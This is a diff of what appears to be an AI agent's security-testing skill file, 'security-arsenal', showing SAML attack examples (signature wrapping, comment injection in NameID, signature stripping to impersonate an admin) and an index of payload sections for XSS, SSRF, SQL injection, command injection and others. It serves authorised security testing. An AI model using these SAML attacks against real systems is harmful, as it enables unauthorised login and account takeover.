@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/security-arsenal/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/security-arsenal/SKILL.md on 2026-10-21 -->
+
 ---
 name: security-arsenal
 description: Security payloads, bypass tables, wordlists, gf pattern names, always-rejected bug list, and conditionally-valid-with-chain table. Use when you need specific payloads for XSS/SSRF/SQLi/XXE/NoSQLi/command injection/SSTI/IDOR/path-traversal/HTTP smuggling/WebSocket/MFA bypass, bypass techniques, or to check if a finding is submittable. Also use when asked about what NOT to submit.
@@ -9,6 +11,9 @@ license: MIT
 category: redteam
 tags: [arsenal, tools, security, redteam]
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/security-arsenal`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/security-arsenal/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/security-arsenal`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/security-arsenal/…')`，不要相对 `references/legacy/` 解析。
 
@@ -659,7 +664,7 @@ asyncio.run(race())
 ```xml
 <!-- Original valid assertion: -->
 <saml:Assertion ID="legit">
-  <NameID><EMAIL-REDACTED></NameID>
+  <NameID>user@company.com</NameID>
   <ds:Signature>VALID_SIGNATURE_OVER_legit</ds:Signature>
 </saml:Assertion>
 
@@ -667,10 +672,10 @@ asyncio.run(race())
 <!-- Server validates signature on #legit but processes #evil instead. -->
 <saml:Response>
   <saml:Assertion ID="evil">
-    <NameID><EMAIL-REDACTED></NameID>     <!-- Attacker-controlled -->
+    <NameID>admin@company.com</NameID>     <!-- Attacker-controlled -->
   </saml:Assertion>
   <saml:Assertion ID="legit">              <!-- Original stays valid -->
-    <NameID><EMAIL-REDACTED></NameID>
+    <NameID>user@company.com</NameID>
     <ds:Signature>VALID_SIGNATURE</ds:Signature>
   </saml:Assertion>
 </saml:Response>
@@ -678,19 +683,19 @@ asyncio.run(race())
 
 ### Attack 2: Comment Injection in NameID
 ```xml
-<!-- Original: <EMAIL-REDACTED> -->
+<!-- Original: user@company.com -->
 <!-- Injected:  -->
 <NameID>admin<!---->@company.com</NameID>
-<!-- XML parsers strip comments: <EMAIL-REDACTED> -->
-<!-- SAML validator sees "<EMAIL-REDACTED>" (before comment) -->
-<!-- Application uses "<EMAIL-REDACTED>" (after comment stripped) -->
+<!-- XML parsers strip comments: admin@company.com -->
+<!-- SAML validator sees "user@company.com" (before comment) -->
+<!-- Application uses "admin@company.com" (after comment stripped) -->
 ```
 
 ### Attack 3: Signature Stripping
 ```
 1. Capture SAMLResponse (base64 decode from browser)
 2. Remove or modify the <Signature> element entirely
-3. Change NameID to <EMAIL-REDACTED>
+3. Change NameID to admin@company.com
 4. Re-encode and submit
 5. If server doesn't validate signature presence = admin login
 ```
@@ -942,3 +947,31 @@ def welch_t(a, b):
 ```
 
 Same rule applies to blind boolean oracles where the diff is response-length or status-code under jitter — sample, don't assume.
+
+## 壳层新增（2026-11-21 同步）
+
+> 完整原文（含完整 CVE 表 / 变体矩阵 / 命令全集）：`skill_view(name='security-arsenal', file_path='references/full.md')`
+<!-- split-index -->
+## Section index
+- [XSS PAYLOADS](references/split-01-xss-payloads.md)
+- [SSRF PAYLOADS](references/split-02-ssrf-payloads.md)
+- [SQL INJECTION PAYLOADS](references/split-03-sql-injection-payloads.md)
+- [XXE PAYLOADS](references/split-04-xxe-payloads.md)
+- [PATH TRAVERSAL PAYLOADS](references/split-05-path-traversal-payloads.md)
+- [IDOR / AUTH BYPASS PAYLOADS](references/split-06-idor-auth-bypass-payloads.md)
+- [AUTHENTICATION BYPASS PAYLOADS](references/split-07-authentication-bypass-payloads.md)
+- [NOSQL INJECTION PAYLOADS (MongoDB)](references/split-08-nosql-injection-payloads-mongodb.md)
+- [COMMAND INJECTION PAYLOADS](references/split-09-command-injection-payloads.md)
+- [SSTI DETECTION PAYLOADS (All Engines)](references/split-10-ssti-detection-payloads-all-engines.md)
+- [HTTP SMUGGLING PAYLOADS](references/split-11-http-smuggling-payloads.md)
+- [WEBSOCKET PAYLOADS](references/split-12-websocket-payloads.md)
+- [MFA / 2FA BYPASS PAYLOADS](references/split-13-mfa-2fa-bypass-payloads.md)
+- [SAML ATTACKS](references/split-14-saml-attacks.md)
+- [GF PATTERN NAMES (tomnomnom/gf)](references/split-15-gf-pattern-names-tomnomnom-gf.md)
+- [ALWAYS REJECTED — NEVER SUBMIT](references/split-16-always-rejected-never-submit.md)
+- [CONDITIONALLY VALID — REQUIRES CHAIN](references/split-17-conditionally-valid-requires-chain.md)
+- [WORDLISTS (Installed in ~/wordlists/)](references/split-18-wordlists-installed-in-wordlists.md)
+- [Verification](references/split-19-verification.md)
+- [Pitfalls](references/split-20-pitfalls.md)
+- [Related Skills & Chains](references/split-21-related-skills-chains.md)
+- [Operator Notes](references/split-22-operator-notes.md)
